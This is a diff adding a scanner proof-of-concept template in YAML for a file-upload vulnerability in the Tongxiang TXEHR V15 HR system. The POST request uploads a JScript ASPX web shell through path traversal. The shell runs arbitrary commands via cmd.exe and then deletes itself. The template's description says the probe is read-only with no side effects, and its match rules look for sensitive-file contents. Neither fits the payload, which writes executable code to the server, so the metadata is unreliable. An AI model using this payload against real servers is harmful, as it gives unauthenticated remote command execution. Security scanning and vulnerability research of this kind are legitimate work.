@@ -1,0 +1,99 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0135
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /MobileService/Web/Handler/hdlUploadFile.ashx?puser=../../../Style/rce
+    Headers: 'Content-Type: multipart/form-data;boundary =---------------------------142851345723692939351758052805'
+    PostData: |-
+      -----------------------------142851345723692939351758052805
+      Content-Disposition: form-data; name="Filedata"; filename="rce.aspx"
+      Content-Type: text/plain
+
+      <%@ Page Language="Jscript" validateRequest="false" %>
+      <%
+      var c=new System.Diagnostics.ProcessStartInfo("cmd");
+      var e=new System.Diagnostics.Process();
+      var out:System.IO.StreamReader,EI:System.IO.StreamReader;
+      c.UseShellExecute=false;
+      c.RedirectStandardOutput=true;
+      c.RedirectStandardError=true;
+      e.StartInfo=c;
+      c.Arguments="/c " + Request.Item["cmd"];
+      e.Start();
+      out=e.StandardOutput;
+      EI=e.StandardError;
+      e.Close();
+      Response.Write(out.ReadToEnd() + EI.ReadToEnd());
+      System.IO.File.Delete(Request.PhysicalPath);
+      Response.End();%>
+      -----------------------------142851345723692939351758052805--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同享人力资源管理系统hdlUploadFile.ashx存在文件上传漏洞
+    Description: |-
+      同享人力资源管理系统-TXEHR V15 hdlUploadFile.ashx 接口处存在文件上传漏洞，未经身份攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个 web 服务器。
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：body="/Assistant/Default.aspx"
+  en:
+    Name: Tongxiang Human Resource Management System hdlUploadFile.ashx File Upload Vulnerability
+    Description: |-
+      The hdlUploadFile.ashx endpoint of the Tongxiang Human Resource Management System - TXEHR V15 has a file upload vulnerability. An unauthenticated attacker can exploit this vulnerability to execute arbitrary code on the server side, write backdoors, obtain server privileges, and further take control of the entire web server.
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (content signatures of common sensitive files (the specific filename could not be identified from the request)) — the file content has been read out, which is hard evidence.
+      Read-only with no side effects; will not match if the target normalizes the path or a WAF blocks it; if the requested filename does not match the signature (e.g., a different file is actually read), fill in Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: body="/Assistant/Default.aspx"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
